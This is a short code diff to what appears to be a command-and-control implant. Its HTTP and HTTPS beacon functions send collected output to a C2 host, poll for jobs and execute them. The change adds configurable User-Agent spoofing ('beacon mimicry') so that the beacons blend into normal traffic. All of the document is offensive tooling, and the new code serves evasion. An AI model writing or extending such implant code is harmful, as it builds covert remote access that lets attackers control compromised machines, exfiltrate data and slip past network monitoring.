@@ -311,6 +311,9 @@ def _cycle_tcp(tc_h, tc_p):
     return 0
 
 
+lr_i = 0          # legacy cross-function loop counter (explicit top-level global)
+
+
 def _beacon_http(bb_h, bb_p):
     # One HTTP beacon: upload pending output (one POST /beacon), poll for
     # jobs, execute them, buffer their output for the next beacon.
@@ -322,6 +325,12 @@ def _beacon_http(bb_h, bb_p):
     bb_req = "POST /beacon HTTP/1.1\r\n"
     bb_req = bb_req + "Host: " + bb_h + ":" + bb_p + "\r\n"
     bb_req = bb_req + "Content-Type: text/plain\r\n"
+    # Beacon mimicry: a UA configured in C2/UA (e.g. by ua_probe.cube)
+    # rides with every beacon; absent key -> no User-Agent header, the
+    # historical behavior.
+    bb_ua = config.get("C2", "UA")
+    if bb_ua != "":
+        bb_req = bb_req + "User-Agent: " + bb_ua + "\r\n"
     bb_req = bb_req + "Content-Length: " + str(len(bb_body)) + "\r\n"
     bb_req = bb_req + "Connection: close\r\n\r\n"
     bb_req = bb_req + bb_body
@@ -604,7 +613,11 @@ def _beacon_https(bs_h, bs_p):
     bs_body = "ID " + agent_id + "\n" + outbox + "POLL\n"
 
     bs_url = "https://" + bs_h + ":" + bs_p + "/beacon"
-    bs_resp = http.request_body("POST", bs_url, bs_body, "Content-Type: text/plain\n")
+    bs_hdrs = "Content-Type: text/plain\n"
+    bs_ua = config.get("C2", "UA")
+    if bs_ua != "":
+        bs_hdrs = bs_hdrs + "User-Agent: " + bs_ua + "\n"
+    bs_resp = http.request_body("POST", bs_url, bs_body, bs_hdrs)
     if bytes.len(bs_resp) == 0:
         # The beacon failed (no curl / network / TLS refusal).
         return 0
